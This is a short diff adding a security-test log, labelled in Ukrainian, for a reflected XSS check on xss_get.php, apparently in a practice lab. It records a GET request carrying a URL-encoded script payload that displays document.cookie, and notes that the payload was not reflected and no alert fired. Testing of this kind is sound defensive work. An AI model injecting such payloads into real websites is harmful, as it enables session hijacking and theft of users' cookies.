@@ -1,0 +1,7 @@
+# V1 — Reflected XSS (GET) — xss_get.php
+Cookie: security_level=0; PHPSESSID=<сесія bee>
+Запит: GET /xss_get.php?firstname=%3Cscript%3Ealert%28%27V1+%27%2Bdocument.cookie%29%3C%2Fscript%3E&lastname=x&form=submit
+HTTP 200
+Фрагмент відповіді: (payload у відповіді в сирому вигляді НЕ знайдено)
+Payload у відповіді без кодування: НІ
+alert() у браузері: НІ
